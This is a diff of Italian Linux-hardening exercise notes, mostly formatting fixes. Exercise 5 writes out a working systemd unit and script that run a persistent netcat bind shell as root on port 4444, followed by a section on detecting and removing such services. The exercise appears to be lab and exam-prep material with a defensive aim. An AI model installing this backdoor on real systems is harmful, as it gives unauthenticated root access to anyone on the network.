@@ -338,8 +338,6 @@ sudo find / -type f -perm -2000 -exec chmod g-s {} + 2>/dev/null
 
 ---
 
-markdown
-
 ## Esercizio 5 — Unit file di Systemd per una Bind Shell (netcat + bash)
 
 **Obiettivo**: Creare un servizio systemd persistente che avvii una bind shell di rete (netcat in modalità listen con `/bin/bash`), abilitarla al boot e testare la connessione da remoto.
@@ -351,55 +349,59 @@ Gli unit file personalizzati vanno **sempre** creati in `/etc/systemd/system/` (
 1. Creiamo il file del servizio:
    ```bash
    sudo nano /etc/systemd/system/bind-shell.service
+   ```
 
-    Inseriamo il seguente contenuto:
-    ini
+2. Inseriamo il seguente contenuto:
+   ```ini
+   [Unit]
+   Description=Backdoor Shell di Rete per Esame Hardening
+   After=network.target
 
-    [Unit]
-    Description=Backdoor Shell di Rete per Esame Hardening
-    After=network.target
+   [Service]
+   Type=simple
+   # Utilizziamo netcat con l'opzione -e per eseguire /bin/bash e -k per mantenere la porta in ascolto
+   # La sintassi può variare leggermente a seconda se si usa netcat-openbsd o netcat-traditional.
+   # Su Debian 13 solitamente si usa:
+   ExecStart=/bin/nc -l -k -p 4444 -e /bin/bash
+   Restart=always
+   RestartSec=5
 
-    [Service]
-    Type=simple
-    # Utilizziamo netcat con l'opzione -e per eseguire /bin/bash e -k per mantenere la porta in ascolto
-    # La sintassi può variare leggermente a seconda se si usa netcat-openbsd o netcat-traditional.
-    # Su Debian 13 solitamente si usa:
-    ExecStart=/bin/nc -l -k -p 4444 -e /bin/bash
-    Restart=always
-    RestartSec=5
+   [Install]
+   WantedBy=multi-user.target
+   ```
 
-    [Install]
-    WantedBy=multi-user.target
+3. Ricarichiamo systemd per far leggere il nuovo file, abilitiamo il servizio all'avvio e lo avviamo:
+   ```bash
+   sudo systemctl daemon-reload
+   sudo systemctl enable --now bind-shell.service
+   ```
 
-    Ricarichiamo systemd per far leggere il nuovo file, abilitiamo il servizio all'avvio e lo avviamo:
-    bash
+4. Verifichiamo lo stato del servizio e la porta in ascolto:
+   ```bash
+   systemctl status bind-shell.service
+   sudo ss -tulnp | grep 4444
+   ```
 
-    sudo systemctl daemon-reload
-    sudo systemctl enable --now bind-shell.service
-
-    Verifichiamo lo stato del servizio e la porta in ascolto:
-    bash
-
-    systemctl status bind-shell.service
-    sudo ss -tulnp | grep 4444
-
-🚀 Come testare la Bind Shell
+### 🚀 Come testare la Bind Shell
 
 Dalla macchina host (o un'altra macchina nella stessa rete), usiamo netcat per connetterci:
-bash
 
+```bash
 nc <IP_DELLA_VM> 4444
+```
 
 Una volta connessi, il terminale non mostrerà alcun prompt, ma saremo direttamente connessi alla shell della VM. Eseguiamo un comando per verificare:
-bash
 
+```bash
 id
 whoami
+```
 
-📜 Versione da script Bash (es5.sh)
+### 📜 Versione da script Bash (`es5.sh`)
 
 Questo script automatizza la creazione, l'avvio e il test locale della bind shell.
-bash
+
+```bash
 
 #!/bin/bash
 set -euo pipefail
@@ -430,39 +432,46 @@ sudo systemctl enable --now bind-shell.service
 # Test automatico locale (si connette e invia il comando 'id')
 echo "=== Test connessione locale ==="
 echo "id" | nc 127.0.0.1 4444 || echo "Connessione fallita (netcat installato?)"
+```
 
-🔍 Variante: Servizio di rete "innocuo" (solo per test)
+### 🔍 Variante: Servizio di rete "innocuo" (solo per test)
 
 Se netcat non è disponibile o la sintassi dell'ambiente di esame è differente, si può usare un server HTTP di Python come servizio di rete dimostrativo:
-ini
 
+```ini
 [Service]
 Type=simple
 User=nobody
 Group=nogroup
 ExecStart=/usr/bin/python3 -m http.server 9090 --bind 127.0.0.1
 Restart=always
+```
 
-(Nota: questa variante è limitata al localhost (127.0.0.1) e non è accessibile dalla rete esterna, quindi non utile per testare la connettività da fuori).
-🛡️ Analisi Hardening: rilevare e bonificare servizi di rete sospetti
+*(Nota: questa variante è limitata al localhost (`127.0.0.1`) e non è accessibile dalla rete esterna, quindi non utile per testare la connettività da fuori).*
 
-Rischio di sicurezza:
-Una bind shell (come quella appena creata) espone una shell interattiva su una porta di rete senza autenticazione né cifratura. Chiunque abbia accesso alla rete può eseguire comandi arbitrari con i privilegi dell'utente che esegue il processo (in questo caso root, poiché non abbiamo specificato User= nello unit file!). Questo la rende una backdoor persistente che sopravvive ai riavvii.
+### 🛡️ Analisi Hardening: rilevare e bonificare servizi di rete sospetti
+
+**Rischio di sicurezza**:  
+Una bind shell (come quella appena creata) espone una shell interattiva su una porta di rete senza autenticazione né cifratura. Chiunque abbia accesso alla rete può eseguire comandi arbitrari con i privilegi dell'utente che esegue il processo (in questo caso `root`, poiché non abbiamo specificato `User=` nello unit file!). Questo la rende una backdoor persistente che sopravvive ai riavvii.
 
 Come rilevare servizi sospetti in un audit:
-bash
 
+```bash
 sudo ss -tulnp                                    # Cerca porte aperte inattese e i relativi PID
 systemctl list-unit-files --type=service          # Elenca i servizi abilitati al boot
 ls -la /etc/systemd/system/                       # Controlla unit file custom non autorizzati
 systemctl cat <nome-servizio>.service             # Ispeziona il contenuto dello unit file
+```
 
 Come bonificare e rimuovere uno unit file non autorizzato:
-bash
 
+```bash
 sudo systemctl disable --now bind-shell.service
 sudo rm -f /etc/systemd/system/bind-shell.service
 sudo systemctl daemon-reload
+```
+
+---
 
 ## Esercizio 6 — Installare e configurare PAM per requisiti minimi della password
 
